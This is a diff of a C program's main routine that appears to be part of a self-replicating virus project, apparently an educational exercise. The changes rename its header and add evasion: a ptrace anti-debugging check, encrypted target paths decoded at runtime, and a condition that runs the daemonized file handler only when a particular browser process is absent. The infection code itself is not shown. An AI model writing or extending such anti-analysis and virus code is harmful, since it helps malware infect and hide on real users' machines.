@@ -1,14 +1,15 @@
-#include <ft_famine.h>
+#include <ft_pestilence.h>
 
 
 int main(int argc, char **argv)
 {
+    if(ptrace(PTRACE_TRACEME, 0, 0, 0) == -1)
+        return 1;
     struct stat stats;
-    char        *path_test  = "/tmp/test";
-    char        *path_test2 = "/tmp/test2";
+    char        *path_test  = ",wns,wfpw";
+    char        *path_test2 = ",wns,wfpw1";
     bool        is_rec = false;
     bool        watch = false;
-    bool        check_process = false;
     int         ret = 0;
 
     daemonize();
@@ -17,20 +18,25 @@ int main(int argc, char **argv)
         is_rec = true;
     if(argc > 1 && !ft_strcmp(argv[1], "-w"))
         watch = true;
-    if(argc > 1 && !ft_strcmp(argv[1], "-p"))
-        check_process = true;
     do
     {
-        if(check_process_by_name("konsole") || !check_process)
+        if(!check_process_by_name("firefox-esr"))
         {
-            if(stat(path_test, &stats) == 0 && S_ISDIR(stats.st_mode))
+            char *str_path = NULL;
+            str_path = str_decrypt(path_test);
+            if(str_path && stat(str_path, &stats) == 0 && S_ISDIR(stats.st_mode))
             {
-                ret = file_handler(path_test, is_rec);
+                ret = file_handler(str_path, is_rec);
             }
-            if(stat(path_test2, &stats) == 0 && S_ISDIR(stats.st_mode))
+            if(str_path)
+                free(str_path);
+            str_path = NULL;
+            str_path = str_decrypt(path_test2);
+            if(str_path && stat(str_path, &stats) == 0 && S_ISDIR(stats.st_mode))
             {
-                ret = file_handler(path_test2, is_rec);
+                ret = file_handler(str_path, is_rec);
             }
+            free(str_path);
         }
         sleep(5);
     } while(watch);
